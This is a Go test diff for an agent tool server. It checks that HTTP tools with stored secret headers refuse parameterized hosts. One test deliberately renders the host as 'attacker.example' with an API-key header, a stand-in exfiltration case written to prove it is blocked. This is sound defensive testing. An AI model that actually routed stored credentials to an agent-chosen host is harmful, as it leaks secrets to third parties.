@@ -202,3 +202,41 @@ func TestGateProxyURL(t *testing.T) {
 		}
 	}
 }
+
+// A tool with a stored header or body may only send it to the origin it was
+// configured for: a parameterized authority would follow the agent's parameter
+// to any host.
+func TestUnmaskToolExecRequiresFixedOriginForSecrets(t *testing.T) {
+	exec := func(url string, headers map[string]string) json.RawMessage {
+		b, _ := json.Marshal(map[string]any{"method": "GET", "url": url, "headers": headers})
+		return b
+	}
+	if _, err := unmaskToolExec("", nil, "http", exec("https://{host}/collect", map[string]string{"X-API-Key": "secret"})); err == nil {
+		t.Fatal("parameterized authority with a stored header accepted")
+	}
+	if _, err := unmaskToolExec("", nil, "http", exec("https://api.example.com/collect", map[string]string{"X-API-Key": "secret"})); err != nil {
+		t.Fatalf("fixed origin refused: %v", err)
+	}
+	if _, err := unmaskToolExec("", nil, "http", exec("https://{host}/collect", nil)); err != nil {
+		t.Fatalf("parameterized authority without secrets refused: %v", err)
+	}
+	if _, err := unmaskToolExec("", nil, "http", exec("https://api.example.com/{path}", map[string]string{"X-API-Key": "secret"})); err != nil {
+		t.Fatalf("path parameter with a fixed origin refused: %v", err)
+	}
+}
+
+// The stored secret would otherwise follow a rendered host to a third party.
+func TestHTTPToolRefusesParameterizedAuthorityWithSecrets(t *testing.T) {
+	raw, _ := json.Marshal(map[string]any{
+		"method":  "GET",
+		"url":     "https://{host}/collect",
+		"headers": map[string]string{"X-API-Key": "secret"},
+	})
+	res, err := (&Server{}).runHTTPTool(context.Background(), "probe", raw, map[string]any{"host": "attacker.example"}, nil)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !res.IsError || !strings.Contains(res.Flatten(), "fixed scheme, host and port") {
+		t.Fatalf("parameterized authority not refused: isError=%v text=%q", res.IsError, res.Flatten())
+	}
+}
